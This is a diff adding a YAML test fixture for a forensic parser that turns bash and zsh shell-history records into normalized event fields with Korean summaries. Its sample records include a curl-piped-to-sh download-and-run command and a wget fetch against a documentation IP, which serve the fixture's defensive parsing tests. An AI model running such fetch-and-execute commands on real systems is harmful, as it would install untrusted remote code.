@@ -1,0 +1,57 @@
+mapping: mappings/shell_history/_artifact.yaml
+artifact: shell_history
+cases:
+- name: a bash command with its time
+  record:
+    kind: command
+    shell: bash
+    user: bob
+    command: curl -s http://203.0.113.9/x | sh
+    ts: 1667000000
+  expect:
+    host: null
+    channel: ''
+    event_code: null
+    lane: process
+    event_type: shell_command
+    columns:
+      command_line: curl -s http://203.0.113.9/x | sh
+      actor_account: bob
+      event_type: shell_command
+    attrs:
+      program: bash
+    summary: '셸 명령 bob (bash): curl -s http://203.0.113.9/x | sh'
+    times:
+    - - ts
+      - executed
+      - 1667000000
+      - epoch
+    issues: []
+- name: a zsh extended command
+  record:
+    kind: command
+    shell: zsh
+    user: root
+    ts: 1667000000
+    duration_ms: 3000
+    command: wget http://203.0.113.9/x
+  expect:
+    host: null
+    channel: ''
+    event_code: null
+    lane: process
+    event_type: shell_command
+    columns:
+      command_line: wget http://203.0.113.9/x
+      actor_account: root
+      event_type: shell_command
+    attrs:
+      program: zsh
+      duration_ms: 3000
+    summary: '셸 명령 root (zsh): wget http://203.0.113.9/x'
+    times:
+    - - ts
+      - executed
+      - 1667000000
+      - epoch
+    issues: []
